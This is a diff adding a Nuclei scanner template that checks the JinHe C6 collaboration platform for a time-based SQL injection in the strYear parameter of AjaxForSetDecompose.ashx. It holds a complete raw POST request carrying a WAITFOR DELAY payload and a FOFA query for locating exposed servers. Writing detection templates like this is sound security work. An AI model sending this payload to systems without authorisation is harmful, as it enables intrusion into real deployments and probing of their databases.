@@ -1,0 +1,48 @@
+id: jinhe-c6-ajaxforsetdecompose-sqli
+
+info:
+  name: JinHe C6 AjaxForSetDecompose.ashx strYear time-based SQL injection
+  author: Tjpan
+  severity: critical
+  description: |
+    金和C6协同管理平台 /c6/JHSoft.Web.CostControl/Decompose/AjaxForSetDecompose.ashx 接口的
+    strYear 参数存在 SQL 注入。当 strType=getDetpCollect 时，strYear 被拼接进 SQL 语句执行，
+    注入 waitfor delay 可触发 MSSQL 延时等待，属时间盲注。
+    本模板以 5 秒延时为验证载荷，需同时满足响应码 200 且耗时落在 5~12 秒区间才判定存在注入——
+    上界用于排除"服务器本身响应就慢"的误报，状态码 200 用于排除"500 报错页耗时也超 5 秒"的误报。
+    影响版本: 金和C6协同管理平台。FOFA: app="金和网络-金和OA" || body="JHSoft.Web.AddMenu"
+  classification:
+    cwe-id: CWE-89
+  tags: jinhe,c6,sqli,time-based,mssql,waitfor
+
+http:
+  - raw:
+      # 时间盲注：strYear 注入 waitfor delay '0:0:5'
+      # 注释只能写在 raw 字面量块外面：块内每一行都是请求原文，写 # 会被当成非法请求头
+      - |
+        @timeout: 30s
+        POST /c6/JHSoft.Web.CostControl/Decompose/AjaxForSetDecompose.ashx HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/152.0.0.0 Safari/537.36
+        Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8
+        Accept-Encoding: gzip, deflate
+        Accept-Language: zh-CN,zh;q=0.9
+        Content-Type: application/x-www-form-urlencoded
+
+        strType=getDetpCollect&strYear=1' waitfor delay '0:0:5' --
+
+    matchers-condition: and
+    matchers:
+      # 状态码必须为 200：目标返回 500 报错时耗时同样可能超过 5 秒，
+      # 只卡耗时会把报错页面误判成延时注入，故必须同时限定 200。
+      - type: status
+        status:
+          - 200
+      # 下界 5s：对应注入的 WAITFOR DELAY '0:0:5'
+      - type: dsl
+        dsl:
+          - "duration >= 5"
+      # 上界 12s：排除服务器本身慢导致的误报（不能写成 5 <= duration <= 12，nuclei DSL 不支持链式比较）
+      - type: dsl
+        dsl:
+          - "duration <= 12"
